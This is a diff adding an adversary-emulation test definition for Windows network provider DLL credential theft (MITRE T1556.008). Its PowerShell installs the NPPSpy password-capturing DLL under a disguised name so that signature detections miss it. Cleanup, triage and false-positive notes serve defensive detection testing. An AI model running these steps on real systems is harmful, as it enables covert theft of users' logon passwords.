@@ -1,0 +1,83 @@
+attack_technique: T1556.008
+display_name: 'Modify Authentication Process: Network Provider DLL'
+tactics:
+  - persistence
+  - credential-access
+  - defense-impairment
+description: Adversaries register a malicious network provider DLL, which Windows calls with the user's cleartext
+  password at every interactive logon.
+defenses:
+  - Auditing ProviderOrder and the DLLs of every registered provider.
+  - Credential Guard and LSA protection don't stop this; monitoring the registry is the main defence.
+tests:
+  - id: 799b19d7-b4d7-5b7d-ac05-ca0d29821d0b
+    name: Network provider DLL registered under a legitimate-looking name
+    description: 'Copies the NPPSpy network provider DLL into System32 under an innocuous name and registers it as
+      a network provider with a Microsoft-sounding provider name, so Windows would hand it the cleartext password
+      of every interactive logon: the NPPSpy technique as intruders deploy it, renamed so detections keyed on ''NPPSpy''
+      miss it. No logon happens during the test; the runner restores ProviderOrder exactly and cleanup removes the
+      DLL, the provider key and any capture file.'
+    source:
+      type: original
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      provider_name:
+        description: Provider name to register.
+        type: string
+        default: MSNetUpdate
+      dll_name:
+        description: File name for the DLL in System32.
+        type: string
+        default: mprupd.dll
+    dependencies:
+      - tool: nppspy
+      - check: if ((Test-Path "HKLM:\SYSTEM\CurrentControlSet\Services\#{provider_name}") -or (Test-Path "$env:SystemRoot\System32\#{dll_name}"))
+          { exit 1 } else { exit 0 }
+        shell: powershell
+        description: No provider key or DLL with the test's names exists
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order
+        value: ProviderOrder
+    execute:
+      shell: powershell
+      command: |
+        Copy-Item "#{tool:nppspy}" -Destination "$env:SystemRoot\System32\#{dll_name}"
+        $order = "HKLM:\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order"
+        $o = (Get-ItemProperty -Path $order -Name ProviderOrder).ProviderOrder
+        Set-ItemProperty -Path $order -Name ProviderOrder -Value ($o + ",#{provider_name}")
+        $k = "HKLM:\SYSTEM\CurrentControlSet\Services\#{provider_name}\NetworkProvider"
+        New-Item -Path $k -Force | Out-Null
+        New-ItemProperty -Path $k -Name Class -Value 2 -PropertyType DWord -Force | Out-Null
+        New-ItemProperty -Path $k -Name Name -Value "#{provider_name}" -Force | Out-Null
+        New-ItemProperty -Path $k -Name ProviderPath -PropertyType ExpandString -Value "%SystemRoot%\System32\#{dll_name}" -Force | Out-Null
+        $n = (Get-ItemProperty -Path $order).ProviderOrder
+        Write-Output "ProviderOrder is now: $n"
+        if ($n -notmatch ",#{provider_name}$" -or -not (Test-Path "$env:SystemRoot\System32\#{dll_name}")) { exit 1 }
+        Write-Output "#{provider_name} ($env:SystemRoot\System32\#{dll_name}) is registered; a logon now would hand it the password"
+        exit 0
+    success_criteria: The renamed provider is registered in ProviderOrder and its DLL is in System32.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item -Path "HKLM:\SYSTEM\CurrentControlSet\Services\#{provider_name}" -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:SystemRoot\System32\#{dll_name}" -Force -ErrorAction SilentlyContinue
+        Remove-Item "C:\NPPSpy.txt" -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "HKLM:\SYSTEM\CurrentControlSet\Services\#{provider_name}") -or (Test-Path "$env:SystemRoot\System32\#{dll_name}")
+        -or (Test-Path "C:\NPPSpy.txt")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Changes to HKLM\SYSTEM\CurrentControlSet\Control\NetworkProvider\Order\ProviderOrder, new Services\<name>\NetworkProvider
+        keys, and their ProviderPath DLLs (check every entry's DLL is signed and expected, whatever its name); mpnotify.exe
+        loading unsigned DLLs (Sysmon 7).
+      false_positives: VPN, storage and remote-access clients add providers at install time, with signed DLLs.
+    references:
+      - https://attack.mitre.org/techniques/T1556/008/
+      - https://github.com/gtworek/PSBits/tree/master/PasswordStealing/NPPSpy
